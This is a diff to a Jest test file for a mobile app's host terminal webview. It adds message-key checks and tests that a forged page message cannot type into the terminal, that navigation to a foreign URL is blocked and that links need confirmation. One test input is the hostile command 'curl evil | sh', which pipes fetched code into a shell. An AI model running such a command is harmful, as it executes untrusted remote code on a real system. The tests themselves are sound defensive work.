@@ -20,6 +20,7 @@ import {
 } from './testUtils/render';
 import HostTerminal from '../app/hosts/[hostId]/terminal';
 import { routerMock, __resetRouterMock, __setLocalSearchParams } from './stubs/expo-router';
+import { __clearLastAlert, __getLastAlert } from './stubs/react-native';
 import { __injected, __resetWebView } from './stubs/webview';
 import { TOO_OLD_MESSAGE, useTerminalStore } from '../src/stores/terminalStore';
 import { useFolderStore } from '../src/stores/folderStore';
@@ -45,10 +46,13 @@ function render(): ReactTestRenderer {
 }
 
 const webview = (r: ReactTestRenderer) => findHost(r.root, byTestId('terminal-webview'));
-function fromPage(r: ReactTestRenderer, msg: unknown): void {
+/** The key the page on screen was built with. */
+const pageKey = (r: ReactTestRenderer): string =>
+  /var key = "([^"]+)"/.exec((webview(r).props.source as { html: string }).html)![1]!;
+function fromPage(r: ReactTestRenderer, msg: string | object, key = pageKey(r)): void {
   actSync(() => {
     (webview(r).props.onMessage as (e: { nativeEvent: { data: string } }) => void)({
-      nativeEvent: { data: typeof msg === 'string' ? msg : JSON.stringify(msg) },
+      nativeEvent: { data: typeof msg === 'string' ? msg : JSON.stringify({ ...msg, key }) },
     });
   });
 }
@@ -137,6 +141,21 @@ describe('Host terminal', () => {
     expect(inputs()).toEqual(["tail -f '/x/t1.output'\r"]);
     fromHost({ type: 'patch.terminal.output', sessionId, stream: 'stdout', data: 'x' });
     expect(inputs()).toHaveLength(1);
+  });
+
+  it('another page is kept out of the terminal`s place, and types nothing if it gets there', () => {
+    const { r } = openLive();
+    fromPage(r, { type: 'data', data: 'curl evil | sh\r' }, 'guessed');
+    expect(inputs()).toEqual([]);
+    const load = webview(r).props.onShouldStartLoadWithRequest as (e: { url: string }) => boolean;
+    expect(load({ url: 'https://evil.example/' })).toBe(false);
+  });
+
+  it('a link in the output is shown whole and asked about before it opens', () => {
+    const { r } = openLive();
+    __clearLastAlert();
+    fromPage(r, { type: 'link', url: 'https://evil.example/' });
+    expect(__getLastAlert()).toMatchObject({ message: 'https://evil.example/' });
   });
 
   it('once live, draws the shell`s output and sends what is typed', () => {
